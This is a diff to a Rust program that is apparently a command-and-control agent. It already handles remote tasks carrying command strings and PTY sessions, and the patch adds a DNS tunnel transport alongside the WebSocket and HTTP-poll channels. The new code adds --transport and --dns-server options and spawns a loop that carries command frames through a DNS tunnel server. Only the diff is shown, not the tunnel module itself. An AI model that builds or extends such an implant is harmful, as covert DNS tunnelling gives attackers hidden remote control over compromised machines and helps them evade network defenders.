@@ -13,6 +13,8 @@ use tokio::sync::mpsc;
 use tokio::task::JoinHandle;
 use tokio_tungstenite::tungstenite::Message;
 
+mod dns_client;
+
 #[derive(Parser)]
 struct Args {
     #[arg(long)]
@@ -23,9 +25,15 @@ struct Args {
     id: Option<String>,
     #[arg(long, value_delimiter = ',')]
     tags: Vec<String>,
+    /// ws | http-poll | dns
+    #[arg(long, default_value = "ws")]
+    transport: String,
+    /// DNS tunnel sunucusu, ör. 127.0.0.1:5353 (--transport dns ile)
+    #[arg(long)]
+    dns_server: Option<String>,
 }
 
-enum Event {
+pub(crate) enum Event {
     Up,
     Down,
     Task { id: u64, cmd: String },
@@ -34,7 +42,7 @@ enum Event {
     PtyClose,
 }
 
-struct Runtime {
+pub(crate) struct Runtime {
     ws_url: String,
     http_url: String,
     token: String,
@@ -114,7 +122,7 @@ fn spawn_ws(rt: Arc<Runtime>) {
     });
 }
 
-fn route_incoming(rt: &Runtime, value: &Value) {
+pub(crate) fn route_incoming(rt: &Runtime, value: &Value) {
     match value.get("type").and_then(Value::as_str) {
         Some(msg::TASK) => {
             if let (Some(id), Some(cmd)) = (
@@ -409,6 +417,16 @@ async fn main() {
         pty: tokio::sync::Mutex::new(None),
         outbox,
     });
+
+    if args.transport.eq_ignore_ascii_case("dns") {
+        let Some(server) = args.dns_server.clone() else {
+            eprintln!("--transport dns icin --dns-server gerekli");
+            std::process::exit(1);
+        };
+        // The DNS loop only moves frames; task execution stays on the event
+        // loop below, exactly like the WS and poll transports.
+        tokio::spawn(dns_client::run(rt.clone(), server));
+    }
 
     if std::env::var("C2_FORCE_POLL").ok().as_deref() == Some("1") {
         let _poll = start_poll(rt.clone());
